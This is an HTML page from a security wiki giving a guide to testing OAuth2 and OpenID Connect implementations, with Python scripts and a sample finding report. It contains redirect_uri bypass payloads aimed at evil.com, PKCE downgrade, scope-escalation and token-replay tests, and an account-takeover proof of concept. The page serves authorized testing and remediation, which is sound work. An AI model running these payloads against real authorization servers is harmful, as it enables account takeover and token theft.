@@ -1,0 +1,420 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Testing OAuth2 Implementation Flaws | risks.dev</title>
+<meta name="description" content="Tests OAuth 2.0 and OpenID Connect implementations for authorization code interception, redirect URI manipulation, CSRF in OAuth flows, token leakage,...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/testing-oauth2-implementation-flaws">
+<meta property="og:title" content="Testing OAuth2 Implementation Flaws | risks.dev">
+<meta property="og:description" content="Tests OAuth 2.0 and OpenID Connect implementations for authorization code interception, redirect URI manipulation, CSRF in OAuth flows, token leakage,...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/testing-oauth2-implementation-flaws">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/api-security">API security</a></nav>
+<h1>Testing OAuth2 Implementation Flaws</h1>
+<p class="lead">Tests OAuth 2.0 and OpenID Connect implementations for authorization code interception, redirect URI manipulation, CSRF in OAuth flows, token leakage, scope escalation, and PKCE bypass, using Burp Suite Professional and the EsPReSSO extension to probe the authorization server, client, and token handling. Use when assessing OAuth2/OIDC flows or SSO systems for misconfigurations enabling account takeover.</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-workflow">Workflow</a></li><li><a href="#s-key-concepts">Key Concepts</a></li><li><a href="#s-tools-systems">Tools &amp; Systems</a></li><li><a href="#s-common-scenarios">Common Scenarios</a></li><li><a href="#s-output-format">Output Format</a></li></ul></details>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>Assessing OAuth 2.0 authorization code flow for redirect URI validation weaknesses</li>
+<li>Testing OAuth client applications for CSRF protection (state parameter usage) and PKCE enforcement</li>
+<li>Evaluating token storage, transmission, and lifecycle management in OAuth implementations</li>
+<li>Testing scope escalation where clients request more permissions than authorized</li>
+<li>Assessing OpenID Connect implementations for ID token validation and nonce usage</li>
+</ul>
+<p><strong>Do not use</strong> without written authorization. OAuth testing may result in token theft or unauthorized access.</p>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li>Written authorization specifying the OAuth provider and client applications in scope</li>
+<li>Test OAuth client registered with the authorization server</li>
+<li>Burp Suite Professional for intercepting OAuth redirects and token flows</li>
+<li>Python 3.10+ with <code>requests</code> and <code>oauthlib</code> libraries</li>
+<li>Browser developer tools for observing OAuth redirect chains</li>
+<li>Knowledge of the OAuth 2.0 grant types in use (authorization code, implicit, client credentials)</li>
+</ul>
+<h2 id="s-workflow">Workflow</h2>
+<h3 id="s-step-1-oauth-flow-reconnaissance">Step 1: OAuth Flow Reconnaissance</h3>
+<pre tabindex="0"><code>import requests
+import urllib.parse
+import re
+import hashlib
+import base64
+import secrets
+
+AUTH_SERVER = &quot;https://auth.example.com&quot;
+CLIENT_ID = &quot;test-client-id&quot;
+REDIRECT_URI = &quot;https://app.example.com/callback&quot;
+SCOPE = &quot;openid profile email&quot;
+
+# Discover OAuth endpoints
+well_known = requests.get(f&quot;{AUTH_SERVER}/.well-known/openid-configuration&quot;)
+if well_known.status_code == 200:
+    config = well_known.json()
+    print(&quot;OAuth/OIDC Configuration:&quot;)
+    print(f&quot;  Authorization: {config.get('authorization_endpoint')}&quot;)
+    print(f&quot;  Token: {config.get('token_endpoint')}&quot;)
+    print(f&quot;  UserInfo: {config.get('userinfo_endpoint')}&quot;)
+    print(f&quot;  JWKS: {config.get('jwks_uri')}&quot;)
+    print(f&quot;  Supported grants: {config.get('grant_types_supported')}&quot;)
+    print(f&quot;  Supported scopes: {config.get('scopes_supported')}&quot;)
+    print(f&quot;  PKCE methods: {config.get('code_challenge_methods_supported')}&quot;)
+    auth_endpoint = config['authorization_endpoint']
+    token_endpoint = config['token_endpoint']
+else:
+    # Try common paths
+    for path in [&quot;/authorize&quot;, &quot;/oauth/authorize&quot;, &quot;/oauth2/authorize&quot;, &quot;/auth&quot;]:
+        resp = requests.get(f&quot;{AUTH_SERVER}{path}&quot;, allow_redirects=False)
+        if resp.status_code in (302, 400):
+            print(f&quot;Authorization endpoint found: {AUTH_SERVER}{path}&quot;)
+            auth_endpoint = f&quot;{AUTH_SERVER}{path}&quot;
+            break</code></pre>
+<h3 id="s-step-2-redirect-uri-validation-testing">Step 2: Redirect URI Validation Testing</h3>
+<pre tabindex="0"><code># Test redirect_uri validation strictness
+REDIRECT_BYPASS_PAYLOADS = [
+    # Open redirect variations
+    REDIRECT_URI,                                          # Legitimate
+    &quot;https://evil.com&quot;,                                    # Different domain
+    &quot;https://app.example.com.evil.com/callback&quot;,          # Subdomain of attacker
+    &quot;https://app.example.com@evil.com/callback&quot;,          # URL authority confusion
+    f&quot;{REDIRECT_URI}/../../../evil.com&quot;,                  # Path traversal
+    f&quot;{REDIRECT_URI}?next=https://evil.com&quot;,              # Parameter injection
+    f&quot;{REDIRECT_URI}#https://evil.com&quot;,                   # Fragment injection
+    f&quot;{REDIRECT_URI}%23evil.com&quot;,                         # Encoded fragment
+    &quot;https://app.example.com/callback/../../evil&quot;,        # Relative path
+    &quot;https://APP.EXAMPLE.COM/callback&quot;,                   # Case variation
+    &quot;https://app.example.com/Callback&quot;,                   # Path case variation
+    &quot;https://app.example.com/callback/&quot;,                  # Trailing slash
+    &quot;https://app.example.com/callback?&quot;,                  # Trailing question mark
+    &quot;http://app.example.com/callback&quot;,                    # HTTP downgrade
+    &quot;https://app.example.com:443/callback&quot;,               # Explicit port
+    &quot;https://app.example.com:8443/callback&quot;,              # Different port
+    f&quot;{REDIRECT_URI}/.evil.com&quot;,                          # Dot segment
+    &quot;https://app.example.com/callbackevil&quot;,               # Path prefix match
+    &quot;javascript://app.example.com/callback%0aalert(1)&quot;,   # JavaScript protocol
+]
+
+print(&quot;=== Redirect URI Validation Testing ===\n&quot;)
+for redirect in REDIRECT_BYPASS_PAYLOADS:
+    params = {
+        &quot;response_type&quot;: &quot;code&quot;,
+        &quot;client_id&quot;: CLIENT_ID,
+        &quot;redirect_uri&quot;: redirect,
+        &quot;scope&quot;: SCOPE,
+        &quot;state&quot;: secrets.token_urlsafe(32),
+    }
+    resp = requests.get(auth_endpoint, params=params, allow_redirects=False)
+
+    if resp.status_code == 302:
+        location = resp.headers.get(&quot;Location&quot;, &quot;&quot;)
+        if &quot;code=&quot; in location or redirect in location:
+            status = &quot;ACCEPTED&quot;
+            if redirect != REDIRECT_URI:
+                print(f&quot;  [VULNERABLE] {redirect[:70]} -&gt; Redirect accepted&quot;)
+        else:
+            status = &quot;REDIRECTED&quot;
+    elif resp.status_code == 400:
+        status = &quot;REJECTED&quot;
+    else:
+        status = f&quot;HTTP {resp.status_code}&quot;
+
+    if redirect == REDIRECT_URI:
+        print(f&quot;  [BASELINE] {redirect[:70]} -&gt; {status}&quot;)</code></pre>
+<h3 id="s-step-3-state-parameter-csrf-testing">Step 3: State Parameter (CSRF) Testing</h3>
+<pre tabindex="0"><code># Test 1: Missing state parameter
+params_no_state = {
+    &quot;response_type&quot;: &quot;code&quot;,
+    &quot;client_id&quot;: CLIENT_ID,
+    &quot;redirect_uri&quot;: REDIRECT_URI,
+    &quot;scope&quot;: SCOPE,
+}
+resp = requests.get(auth_endpoint, params=params_no_state, allow_redirects=False)
+if resp.status_code == 302 and &quot;code=&quot; in resp.headers.get(&quot;Location&quot;, &quot;&quot;):
+    print(&quot;[CSRF] Authorization code issued without state parameter&quot;)
+
+# Test 2: State parameter reuse
+state_value = &quot;fixed_state_value_123&quot;
+# Use same state for multiple authorization requests
+for i in range(3):
+    params = {**params_no_state, &quot;state&quot;: state_value}
+    resp = requests.get(auth_endpoint, params=params, allow_redirects=False)
+    if resp.status_code == 302:
+        location = resp.headers.get(&quot;Location&quot;, &quot;&quot;)
+        returned_state = urllib.parse.parse_qs(
+            urllib.parse.urlparse(location).query).get(&quot;state&quot;, [None])[0]
+        if returned_state == state_value:
+            print(f&quot;[INFO] Same state accepted on attempt {i+1} (check client-side validation)&quot;)
+
+# Test 3: Token exchange without state validation (client-side check)
+# Intercept the callback and try exchanging the code without state
+print(&quot;\nNote: State validation is a client-side check. Verify the callback handler validates state.&quot;)</code></pre>
+<h3 id="s-step-4-pkce-bypass-testing">Step 4: PKCE Bypass Testing</h3>
+<pre tabindex="0"><code># Test if PKCE (Proof Key for Code Exchange) is enforced
+
+# Generate PKCE values
+code_verifier = secrets.token_urlsafe(64)[:128]
+code_challenge = base64.urlsafe_b64encode(
+    hashlib.sha256(code_verifier.encode()).digest()
+).decode().rstrip('=')
+
+# Test 1: Authorization request without PKCE
+params_no_pkce = {
+    &quot;response_type&quot;: &quot;code&quot;,
+    &quot;client_id&quot;: CLIENT_ID,
+    &quot;redirect_uri&quot;: REDIRECT_URI,
+    &quot;scope&quot;: SCOPE,
+    &quot;state&quot;: secrets.token_urlsafe(32),
+}
+resp = requests.get(auth_endpoint, params=params_no_pkce, allow_redirects=False)
+if resp.status_code == 302 and &quot;code=&quot; in resp.headers.get(&quot;Location&quot;, &quot;&quot;):
+    print(&quot;[PKCE] Authorization code issued without PKCE challenge&quot;)
+
+# Test 2: Token exchange without code_verifier
+auth_code = &quot;captured_auth_code&quot;  # From intercept
+token_resp = requests.post(token_endpoint, data={
+    &quot;grant_type&quot;: &quot;authorization_code&quot;,
+    &quot;code&quot;: auth_code,
+    &quot;redirect_uri&quot;: REDIRECT_URI,
+    &quot;client_id&quot;: CLIENT_ID,
+    # No code_verifier
+})
+if token_resp.status_code == 200:
+    print(&quot;[PKCE] Token issued without code_verifier - PKCE not enforced&quot;)
+
+# Test 3: Token exchange with wrong code_verifier
+token_resp = requests.post(token_endpoint, data={
+    &quot;grant_type&quot;: &quot;authorization_code&quot;,
+    &quot;code&quot;: auth_code,
+    &quot;redirect_uri&quot;: REDIRECT_URI,
+    &quot;client_id&quot;: CLIENT_ID,
+    &quot;code_verifier&quot;: &quot;wrong_verifier_value_that_does_not_match&quot;,
+})
+if token_resp.status_code == 200:
+    print(&quot;[PKCE] Token issued with wrong code_verifier - PKCE validation broken&quot;)
+
+# Test 4: Downgrade from S256 to plain
+params_plain_pkce = {
+    **params_no_pkce,
+    &quot;code_challenge&quot;: code_verifier,  # Plain = verifier itself
+    &quot;code_challenge_method&quot;: &quot;plain&quot;,
+}
+resp = requests.get(auth_endpoint, params=params_plain_pkce, allow_redirects=False)
+if resp.status_code == 302:
+    print(&quot;[PKCE] Plain challenge method accepted - vulnerable to interception&quot;)</code></pre>
+<h3 id="s-step-5-scope-escalation-and-token-testing">Step 5: Scope Escalation and Token Testing</h3>
+<pre tabindex="0"><code># Test 1: Request additional scopes beyond what's registered
+elevated_scopes = [
+    &quot;openid profile email admin&quot;,
+    &quot;openid profile email write:users&quot;,
+    &quot;openid profile email delete:*&quot;,
+    &quot;openid profile email admin:full&quot;,
+    &quot;*&quot;,
+]
+
+for scope in elevated_scopes:
+    params = {
+        &quot;response_type&quot;: &quot;code&quot;,
+        &quot;client_id&quot;: CLIENT_ID,
+        &quot;redirect_uri&quot;: REDIRECT_URI,
+        &quot;scope&quot;: scope,
+        &quot;state&quot;: secrets.token_urlsafe(32),
+    }
+    resp = requests.get(auth_endpoint, params=params, allow_redirects=False)
+    if resp.status_code == 302:
+        location = resp.headers.get(&quot;Location&quot;, &quot;&quot;)
+        if &quot;code=&quot; in location:
+            print(f&quot;[SCOPE] Elevated scope accepted: {scope}&quot;)
+
+# Test 2: Token reuse across clients
+# Use a token from client A on client B's API
+token_a = &quot;access_token_from_client_a&quot;
+resp = requests.get(&quot;https://other-service.example.com/api/resource&quot;,
+    headers={&quot;Authorization&quot;: f&quot;Bearer {token_a}&quot;})
+if resp.status_code == 200:
+    print(&quot;[TOKEN] Token from client A accepted by different service (audience not validated)&quot;)
+
+# Test 3: Refresh token theft and reuse
+refresh_token = &quot;captured_refresh_token&quot;
+# Try using refresh token with different client_id
+token_resp = requests.post(token_endpoint, data={
+    &quot;grant_type&quot;: &quot;refresh_token&quot;,
+    &quot;refresh_token&quot;: refresh_token,
+    &quot;client_id&quot;: &quot;different-client-id&quot;,
+})
+if token_resp.status_code == 200:
+    print(&quot;[TOKEN] Refresh token accepted for different client - not bound to client&quot;)</code></pre>
+<h3 id="s-step-6-implicit-flow-and-token-leakage-testing">Step 6: Implicit Flow and Token Leakage Testing</h3>
+<pre tabindex="0"><code># Test if implicit flow is enabled (should be disabled per OAuth 2.1)
+implicit_params = {
+    &quot;response_type&quot;: &quot;token&quot;,
+    &quot;client_id&quot;: CLIENT_ID,
+    &quot;redirect_uri&quot;: REDIRECT_URI,
+    &quot;scope&quot;: SCOPE,
+    &quot;state&quot;: secrets.token_urlsafe(32),
+}
+resp = requests.get(auth_endpoint, params=implicit_params, allow_redirects=False)
+if resp.status_code == 302:
+    location = resp.headers.get(&quot;Location&quot;, &quot;&quot;)
+    if &quot;access_token=&quot; in location:
+        print(&quot;[IMPLICIT] Implicit flow enabled - token in URL fragment (deprecated/insecure)&quot;)
+
+# Test token leakage via Referer header
+# Check if tokens appear in URLs that could leak via Referer
+print(&quot;\nToken Leakage Checks:&quot;)
+print(&quot;  - Check if access tokens appear in URL query parameters&quot;)
+print(&quot;  - Check if tokens are logged in server access logs&quot;)
+print(&quot;  - Check if callback URL with code is cached by the browser&quot;)
+print(&quot;  - Check if the authorization code is single-use (replay test)&quot;)
+
+# Authorization code replay test
+auth_code_to_replay = &quot;captured_auth_code&quot;
+for attempt in range(3):
+    token_resp = requests.post(token_endpoint, data={
+        &quot;grant_type&quot;: &quot;authorization_code&quot;,
+        &quot;code&quot;: auth_code_to_replay,
+        &quot;redirect_uri&quot;: REDIRECT_URI,
+        &quot;client_id&quot;: CLIENT_ID,
+        &quot;client_secret&quot;: &quot;client_secret_value&quot;,
+    })
+    print(f&quot;  Code replay attempt {attempt+1}: {token_resp.status_code}&quot;)
+    if attempt &gt; 0 and token_resp.status_code == 200:
+        print(&quot;  [VULNERABLE] Authorization code is not single-use&quot;)</code></pre>
+<h2 id="s-key-concepts">Key Concepts</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Term</th>
+<th>Definition</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>Authorization Code Flow</strong></td>
+<td>OAuth 2.0 flow where the client receives an authorization code via redirect, then exchanges it for tokens at the token endpoint</td>
+</tr>
+<tr>
+<td><strong>PKCE</strong></td>
+<td>Proof Key for Code Exchange - extension that binds the authorization request to the token request using a code verifier/challenge, preventing authorization code interception</td>
+</tr>
+<tr>
+<td><strong>Redirect URI Validation</strong></td>
+<td>Authorization server verification that the redirect_uri matches the registered value exactly, preventing code/token theft via open redirect</td>
+</tr>
+<tr>
+<td><strong>State Parameter</strong></td>
+<td>Random value passed in the authorization request and verified in the callback to prevent CSRF attacks on the OAuth flow</td>
+</tr>
+<tr>
+<td><strong>Scope Escalation</strong></td>
+<td>Requesting or obtaining more permissions (scopes) than the client is authorized for, enabling unauthorized access</td>
+</tr>
+<tr>
+<td><strong>Implicit Flow</strong></td>
+<td>Deprecated OAuth flow that returns tokens directly in the URL fragment, vulnerable to token leakage and replay attacks</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-tools-systems">Tools &amp; Systems</h2>
+<ul>
+<li><strong>Burp Suite Professional</strong>: Intercept and manipulate OAuth redirects, authorization codes, and token exchanges</li>
+<li><strong>EsPReSSO (Burp Extension)</strong>: Automated testing of OAuth and OpenID Connect implementations for known vulnerabilities</li>
+<li><strong>oauth2-security-tester</strong>: Dedicated tool for testing OAuth 2.0 flows against common attack patterns</li>
+<li><strong>OWASP ZAP</strong>: Passive scanner that detects OAuth misconfigurations in intercepted traffic</li>
+<li><strong>jwt.io</strong>: Online JWT decoder for analyzing OAuth access tokens and ID tokens</li>
+</ul>
+<h2 id="s-common-scenarios">Common Scenarios</h2>
+<h3 id="s-scenario-social-login-oauth-implementation-assessment">Scenario: Social Login OAuth Implementation Assessment</h3>
+<p><strong>Context</strong>: A web application implements &quot;Login with Google&quot; and &quot;Login with GitHub&quot; using OAuth 2.0 Authorization Code flow. The application is a SaaS platform where account takeover has high business impact.</p>
+<p><strong>Approach</strong>:</p>
+<ol>
+<li>Analyze the OAuth configuration at <code>/.well-known/openid-configuration</code> for both providers</li>
+<li>Test redirect URI validation: discover that the application registers <code>https://app.example.com/callback</code> but the server accepts <code>https://app.example.com/callback/..%2fevil</code></li>
+<li>Test state parameter: authorization request includes state but the callback handler does not validate it (CSRF possible)</li>
+<li>Test PKCE: not implemented for the authorization code flow, making code interception possible on mobile</li>
+<li>Test implicit flow: still enabled despite not being used by the application</li>
+<li>Test scope: application requests <code>openid profile email</code> but the authorization server also grants <code>read:repos</code> without explicit consent</li>
+<li>Test authorization code replay: code can be exchanged twice, indicating lack of single-use enforcement</li>
+<li>Test token audience: access token from Google login accepted by GitHub API endpoint (audience not validated)</li>
+</ol>
+<p><strong>Pitfalls</strong>:</p>
+<ul>
+<li>Only testing the OAuth flow in the browser without intercepting and manipulating redirect parameters</li>
+<li>Not testing both the authorization request and the token exchange independently</li>
+<li>Missing open redirect vulnerabilities in the application that can be chained with OAuth redirect_uri</li>
+<li>Not testing the state parameter validation on the client side (server may include it but client may not check it)</li>
+<li>Assuming PKCE is enforced because the authorization server supports it (client must also send it)</li>
+</ul>
+<h2 id="s-output-format">Output Format</h2>
+<pre tabindex="0"><code>## Finding: OAuth2 Redirect URI Bypass Enables Authorization Code Theft
+
+**ID**: API-OAUTH-001
+**Severity**: Critical (CVSS 9.3)
+**Affected Component**: OAuth 2.0 Authorization Code Flow
+**Authorization Server**: auth.example.com
+
+**Description**:
+The authorization server's redirect_uri validation uses prefix matching
+instead of exact string matching. An attacker can manipulate the redirect_uri
+to redirect the authorization code to an attacker-controlled endpoint,
+enabling account takeover. Additionally, PKCE is not enforced and the
+state parameter is not validated by the client application.
+
+**Proof of Concept**:
+1. Craft authorization URL with manipulated redirect_uri:
+   https://auth.example.com/authorize?response_type=code&amp;client_id=app
+   &amp;redirect_uri=https://app.example.com/callback/../../../evil.com
+   &amp;scope=openid+profile+email&amp;state=abc123
+2. User authenticates and approves consent
+3. Authorization code redirected to https://evil.com?code=AUTH_CODE&amp;state=abc123
+4. Attacker exchanges code at token endpoint (no PKCE required)
+5. Attacker receives access token and ID token for victim's account
+
+**Impact**:
+Complete account takeover for any user who clicks a crafted OAuth login link.
+The attacker gains full access to the user's profile, email, and any
+resources the OAuth scope grants access to.
+
+**Remediation**:
+1. Implement exact string matching for redirect_uri validation (no wildcards, no prefix matching)
+2. Enforce PKCE (S256 method) for all authorization code flow requests
+3. Validate the state parameter in the callback handler before exchanging the code
+4. Disable the implicit flow on the authorization server
+5. Enforce single-use authorization codes with a short TTL (max 60 seconds)
+6. Validate the audience (aud) claim in tokens before accepting them</code></pre>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/api-security">API security</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>testing-oauth2-implementation-flaws</code></li>
+<li>MITRE ATT&amp;CK: T1190, T1059.007, T1552.001, T1027, T1070</li>
+<li>NIST CSF: PR.PS-01, ID.RA-01, PR.DS-10, DE.CM-01</li>
+<li>Tools: <a href="/wiki/security-tools#t-burp-suite-professional">Burp Suite Professional</a>, <a href="/wiki/security-tools#t-espresso-burp-extension">EsPReSSO (Burp Extension)</a>, <a href="/wiki/security-tools#t-oauth2-security-tester">oauth2-security-tester</a>, <a href="/wiki/security-tools#t-owasp-zap">OWASP ZAP</a>, <a href="/wiki/security-tools#t-jwt-io">jwt.io</a></li>
+<li><a href="/skills/testing-oauth2-implementation-flaws/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/configuring-oauth2-authorization-flow">Configuring OAuth 2.0 Authorization Flow</a></li><li><a href="/wiki/guides/implementing-jwt-signing-and-verification">Implementing JWT Signing and Verification</a></li><li><a href="/wiki/guides/testing-jwt-token-security">Testing JWT Token Security</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/implementing-api-threat-protection-with-apigee">Implementing API Threat Protection with Apigee</a></li><li><a href="/wiki/guides/exploiting-oauth-misconfiguration">Exploiting OAuth Misconfiguration</a> <span class="badge">Authorized testing</span></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
